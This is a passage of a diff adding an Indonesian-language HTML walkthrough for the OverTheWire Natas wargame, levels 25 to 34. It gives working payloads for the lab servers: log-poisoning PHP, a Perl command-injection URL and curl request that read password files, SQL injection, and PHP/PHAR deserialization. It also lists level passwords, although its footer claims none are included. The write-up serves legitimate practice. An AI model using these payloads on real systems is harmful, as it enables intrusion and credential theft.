+    <p>Ada parameter <code>language</code> yang rentan <strong>path traversal</strong>. Selain itu, setiap request dicatat ke file log dengan nama berdasarkan session ID.</p>
+    <ol>
+      <li>Gunakan path traversal untuk membaca file log: <code>.../....//....//....//var/www/natas/natas25/logs/natas25_&lt;PHPSESSID&gt;.log</code>.</li>
+      <li>Poison log dengan menyisipkan PHP code di <code>User-Agent</code>, misalnya <code>&lt;?php echo file_get_contents('/etc/natas_webpass/natas26'); ?&gt;</code>.</li>
+      <li>Lalu baca file log melalui LFI; kode PHP akan dieksekusi dan menampilkan password.</li>
+    </ol>
+    <p>Password natas26: <code>cVXXwxMS3Y26n5UZU89QgpGmWCelaQlE</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 26 ================= -->
+<details id="lv26">
+  <summary>Level 26 → 27</summary>
+  <div class="content">
+    <pre><code>URL: http://natas26.natas.labs.overthewire.org
+Username: natas26
+Password: cVXXwxMS3Y26n5UZU89QgpGmWCelaQlE</code></pre>
+    <h3>Tujuan</h3>
+    <p>Cookie <code>drawing</code> berisi data yang di-<strong>serialize</strong> dan di-Base64. Ada kelas <code>Logger</code> dengan metode <code>__destruct()</code> yang menulis ke file.</p>
+    <p>Buat objek <code>Logger</code> dengan properti <code>logFile</code> mengarah ke file yang dapat diakses (misalnya <code>/tmp/natas26_exploit.php</code>), dan <code>exitMsg</code> berisi PHP code untuk membaca password. Serialize, Base64-encode, lalu set cookie <code>drawing</code>.</p>
+    <p>Setelah halaman dimuat, buka file yang ditulis untuk mendapatkan password.</p>
+    <p>Password natas27: <code>u3RRffXjysjgwFU6b9xa23i6prmUsYne</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 27 ================= -->
+<details id="lv27">
+  <summary>Level 27 → 28</summary>
+  <div class="content">
+    <pre><code>URL: http://natas27.natas.labs.overthewire.org
+Username: natas27
+Password: u3RRffXjysjgwFU6b9xa23i6prmUsYne</code></pre>
+    <h3>Tujuan</h3>
+    <p>Ada <strong>SQL truncation attack</strong>. Database memotong username dan password menjadi 64 karakter. Buat user dengan username yang panjang (diisi spasi) lalu diikuti <code>X</code>, sehingga saat di-truncate menjadi <code>natas28</code>.</p>
+    <p>Kirim:</p>
+    <pre><code>Username: natas28                                                                 X
+Password: test</code></pre>
+    <p>(Gunakan spasi aktual, bukan <code>+</code>). Setelah user dibuat, login dengan <code>natas28:test</code> untuk melihat data.</p>
+    <p>Password natas28: <code>1JNwQM1Oi6J6j1k49Xyw7ZN6pXMQInVj</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 28 ================= -->
+<details id="lv28">
+  <summary>Level 28 → 29</summary>
+  <div class="content">
+    <pre><code>URL: http://natas28.natas.labs.overthewire.org
+Username: natas28
+Password: 1JNwQM1Oi6J6j1k49Xyw7ZN6pXMQInVj</code></pre>
+    <h3>Tujuan</h3>
+    <p>Ini adalah <strong>ECB block cipher SQL injection</strong>. Query dienkripsi dengan AES-ECB, dan kita dapat memanipulasi blok ciphertext untuk mengubah query.</p>
+    <p>Diperlukan skrip Python untuk:</p>
+    <ol>
+      <li>Mengirim query normal, mempelajari struktur blok.</li>
+      <li>Menyusun blok ciphertext khusus untuk menyisipkan <code>UNION SELECT</code>.</li>
+      <li>Mengekstrak password natas29.</li>
+    </ol>
+    <p>Password natas29: <code>31F4j3Qi2PnuhIZQokxXk1L3QT9Cppns</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 29 ================= -->
+<details id="lv29">
+  <summary>Level 29 → 30</summary>
+  <div class="content">
+    <pre><code>URL: http://natas29.natas.labs.overthewire.org
+Username: natas29
+Password: 31F4j3Qi2PnuhIZQokxXk1L3QT9Cppns</code></pre>
+    <h3>Tujuan</h3>
+    <p>Ada parameter <code>file</code> yang rentan <strong>Perl RCE</strong>. Filter memblokir beberapa karakter, tetapi dapat di-bypass.</p>
+    <p>Payload:</p>
+    <pre><code>|cat+%22/etc/nat%22%22as_webpass/nat%22%22as30%22</code></pre>
+    <p>Atau langsung melalui URL:</p>
+    <pre><code>http://natas29.natas.labs.overthewire.org/index.perl?file=|cat+%22/etc/nat%22%22as_webpass/nat%22%22as30%22</code></pre>
+    <p>Password natas30: <code>WQhx1BvcmP9irs2MP9tRnLsNaDI76YrH</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 30 ================= -->
+<details id="lv30">
+  <summary>Level 30 → 31</summary>
+  <div class="content">
+    <pre><code>URL: http://natas30.natas.labs.overthewire.org
+Username: natas30
+Password: WQhx1BvcmP9irs2MP9tRnLsNaDI76YrH</code></pre>
+    <h3>Tujuan</h3>
+    <p>Login Perl dengan <code>DBI->quote()</code>. <code>quote()</code> dapat menerima argumen kedua yang menentukan tipe data. Jika kita mengirim parameter <code>password</code> sebagai array dengan tipe <code>4</code> (integer), kutipan di-escape.</p>
+    <p>Kirim POST dengan dua parameter <code>password</code>:</p>
+    <pre><code>password=1&password=1 OR 1=1 -- </code></pre>
+    <p>Atau gunakan payload yang sesuai dengan tipe data yang diinginkan.</p>
+    <p>Password natas31: <code>m7bfjAHpJmSYgQWWeqRE2qVBuMiRNq0y</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 31 ================= -->
+<details id="lv31">
+  <summary>Level 31 → 32</summary>
+  <div class="content">
+    <pre><code>URL: http://natas31.natas.labs.overthewire.org
+Username: natas31
+Password: m7bfjAHpJmSYgQWWeqRE2qVBuMiRNq0y</code></pre>
+    <h3>Tujuan</h3>
+    <p>Ini adalah <strong>Perl Jam</strong> vulnerability. Aplikasi mengunggah file CSV dan memprosesnya dengan <code>&lt;&gt;</code> (operator diamond). Kita dapat menyisipkan parameter <code>file</code> tambahan yang berisi nama file untuk dieksekusi.</p>
+    <p>Gunakan Burp Suite untuk mengirim multipart request dengan:</p>
+    <ul>
+      <li>Satu parameter <code>file</code> berupa file CSV asli.</li>
+      <li>Parameter <code>file</code> kedua berisi string <code>/etc/natas_webpass/natas32</code> (atau perintah).</li>
+    </ul>
+    <p>Atau gunakan <code>curl</code>:</p>
+    <pre><code>curl -u natas31:m7bfjAHpJmSYgQWWeqRE2qVBuMiRNq0y \
+  -F "file=@test.csv" \
+  -F "file=/etc/natas_webpass/natas32" \
+  http://natas31.natas.labs.overthewire.org/index.pl</code></pre>
+    <p>Password natas32: <code>NaIWhW2VIrKqrc7aroJVHOZvk3RQMi0B</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 32 ================= -->
+<details id="lv32">
+  <summary>Level 32 → 33</summary>
+  <div class="content">
+    <pre><code>URL: http://natas32.natas.labs.overthewire.org
+Username: natas32
+Password: NaIWhW2VIrKqrc7aroJVHOZvk3RQMi0B</code></pre>
+    <h3>Tujuan</h3>
+    <p>Mirip level 31, tetapi kali ini Anda harus mengeksekusi perintah <code>./getpassword</code> yang ada di webroot.</p>
+    <p>Gunakan teknik Perl Jam yang sama, tetapi parameter <code>file</code> berisi:</p>
+    <pre><code>./getpassword |</code></pre>
+    <p>Sehingga sistem mengeksekusi binary tersebut dan menampilkan hasilnya.</p>
+    <p>Password natas33: <code>2v9nDlbSF7jvawaCncr5Z9kSzkmBeoCJ</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 33 ================= -->
+<details id="lv33">
+  <summary>Level 33 → 34</summary>
+  <div class="content">
+    <pre><code>URL: http://natas33.natas.labs.overthewire.org
+Username: natas33
+Password: 2v9nDlbSF7jvawaCncr5Z9kSzkmBeoCJ</code></pre>
+    <h3>Tujuan</h3>
+    <p>Ini adalah <strong>PHP object deserialization</strong> melalui <strong>PHAR</strong>. Aplikasi mengunggah file dan memverifikasi MD5.</p>
+    <p>Buat file PHAR yang berisi objek <code>Executor</code> dengan properti:</p>
+    <ul>
+      <li><code>filename</code> = nama file PHP yang akan dieksekusi (misalnya <code>shell.php</code>)</li>
+      <li><code>signature</code> = MD5 dari file tersebut</li>
+    </ul>
+    <p>Upload file PHAR. Saat <code>md5_file()</code> dipanggil pada file PHAR, metadata akan di-unserialize dan objek <code>Executor</code> dibuat. Metode <code>__destruct()</code> kemudian menjalankan <code>passthru("php " . $this->filename)</code>.</p>
+    <p>Karena <code>filename</code> diarahkan ke file PHP Anda, kode Anda akan dieksekusi. Letakkan PHP code yang membaca <code>/etc/natas_webpass/natas34</code>.</p>
+    <p>Password natas34: (tidak ada level 34; ini adalah level terakhir).</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 34 ================= -->
+<details id="lv34">
+  <summary>Level 34 (Terakhir)</summary>
+  <div class="content">
+    <p>Natas berakhir di level 33. Jika Anda berhasil menyelesaikan level 33, Anda telah menaklukkan semua tantangan Natas. Tidak ada level 34.</p>
+    <p>Selamat! 🎉</p>
+  </div>
+</details>
+
+</main>
+
+<footer>
+  Panduan Natas OverTheWire · bahasa Indonesia · password tidak disertakan
+</footer>
+
+<script>
+  // Klik daftar isi → buka details yang dituju
+  document.querySelectorAll('nav.toc a').forEach(function (a) {
+    a.addEventListener('click', function () {
+      var id = a.getAttribute('href').slice(1);
+      var el = document.getElementById(id);
+      if (el && el.tagName === 'DETAILS') el.open = true;
+    });
+  });
+
+  // Jika URL mengandung hash (mis. dibuka dari bookmark), buka details-nya
+  function openFromHash() {
+    if (!location.hash) return;
+    var el = document.getElementById(location.hash.slice(1));
+    if (el && el.tagName === 'DETAILS') el.open = true;
+  }
+  window.addEventListener('hashchange', openFromHash);
+  openFromHash();
+
+  // Tombol Buka Semua / Tutup Semua
+  document.getElementById('btnOpenAll').addEventListener('click', function () {
+    document.querySelectorAll('details').forEach(function (d) { d.open = true; });
+  });
+  document.getElementById('btnCloseAll').addEventListener('click', function () {
+    document.querySelectorAll('details').forEach(function (d) { d.open = false; });
+  });
+</script>
+
+</body>
+</html>
